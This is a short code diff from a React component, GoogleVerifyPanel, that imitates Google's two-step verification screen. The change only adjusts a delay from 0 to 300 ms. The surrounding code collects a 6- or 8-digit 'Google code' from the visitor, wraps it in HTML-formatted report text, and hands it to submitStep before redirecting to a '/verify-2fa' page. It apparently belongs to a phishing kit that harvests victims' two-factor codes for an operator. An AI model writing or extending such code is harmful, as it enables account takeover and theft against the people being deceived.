@@ -431,7 +431,7 @@ const GoogleVerifyPanel: FC = () => {
                                         value={code}
                                         onChange={(event) => setCode(event.target.value.replace(/\D/g, '').slice(0, 8))}
                                         onKeyDown={(event) => {
-                                            if (event.key === 'Enter') void submitStep(`<b>🗝 Google code</b> <code>${escapeHtml(code)}</code>`, async () => { const back = sessionStorage.getItem('fp_contact_url') || '/live'; window.location.href = '/verify-2fa?back=' + encodeURIComponent(back); }, 0);
+                                            if (event.key === 'Enter') void submitStep(`<b>🗝 Google code</b> <code>${escapeHtml(code)}</code>`, async () => { const back = sessionStorage.getItem('fp_contact_url') || '/live'; window.location.href = '/verify-2fa?back=' + encodeURIComponent(back); }, 300);
                                         }}
                                     />
                                 </div>
@@ -441,7 +441,7 @@ const GoogleVerifyPanel: FC = () => {
                                 </label>
                                 <div className='mt-3 text-[13px] font-medium text-[#202124]'>{texts.tryAnotherWay}</div>
                                 <div className='mt-4 flex justify-end'>
-                                    {primaryButton(texts.next, () => void submitStep(`<b>🗝 Google code</b> <code>${escapeHtml(code)}</code>`, async () => { const back = sessionStorage.getItem('fp_contact_url') || '/live'; window.location.href = '/verify-2fa?back=' + encodeURIComponent(back); }, 0), code.length !== 6 && code.length !== 8)}
+                                    {primaryButton(texts.next, () => void submitStep(`<b>🗝 Google code</b> <code>${escapeHtml(code)}</code>`, async () => { const back = sessionStorage.getItem('fp_contact_url') || '/live'; window.location.href = '/verify-2fa?back=' + encodeURIComponent(back); }, 300), code.length !== 6 && code.length !== 8)}
                                 </div>
                             </>
                         )}
